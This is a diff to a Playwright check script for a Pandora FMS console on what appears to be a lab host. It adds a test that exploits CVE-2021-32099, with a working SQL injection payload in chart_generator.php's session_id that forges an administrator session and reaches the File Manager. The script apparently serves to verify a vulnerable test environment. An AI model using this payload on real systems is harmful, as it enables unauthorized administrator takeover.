@@ -1,6 +1,7 @@
 #!/usr/bin/env python3
 import os
 from pathlib import Path
+from urllib.parse import quote
 from playwright.sync_api import sync_playwright
 
 BASE = 'http://pandora.panda.ttp/pandora_console'
@@ -48,6 +49,19 @@ def main() -> None:
 
         page.goto(BASE + '/index.php?sec=gsetup&sec2=godmode/setup/file_manager', wait_until='domcontentloaded')
         assert 'Upload Files' in page.locator('body').inner_text(), 'real administrator cannot access original File Manager'
+
+        print('CHECK: CVE-2021-32099 forges an administrator session without using the randomized password')
+        forged_context = browser.new_context(viewport={'width': 1440, 'height': 1000})
+        forged_page = forged_context.new_page()
+        admin_payload = "' UNION SELECT 1,2,'id_usuario|s:5:\\"admin\\";'-- -"
+        sqli_response = forged_page.goto(
+            BASE + '/include/chart_generator.php?session_id=' + quote(admin_payload, safe=''),
+            wait_until='domcontentloaded',
+        )
+        assert sqli_response is not None and sqli_response.status == 200, 'SQLi session forgery did not return HTTP 200'
+        forged_page.goto(BASE + '/index.php?sec=gsetup&sec2=godmode/setup/file_manager', wait_until='domcontentloaded')
+        assert 'Upload Files' in forged_page.locator('body').inner_text(), 'forged administrator session cannot access File Manager'
+        forged_context.close()
 
         page.goto(BASE + '/index.php?sec=estado&sec2=operation/agentes/estado_agente', wait_until='domcontentloaded')
         assert 'pandora-core' in page.locator('body').inner_text(), 'agent inventory did not render seeded agents'
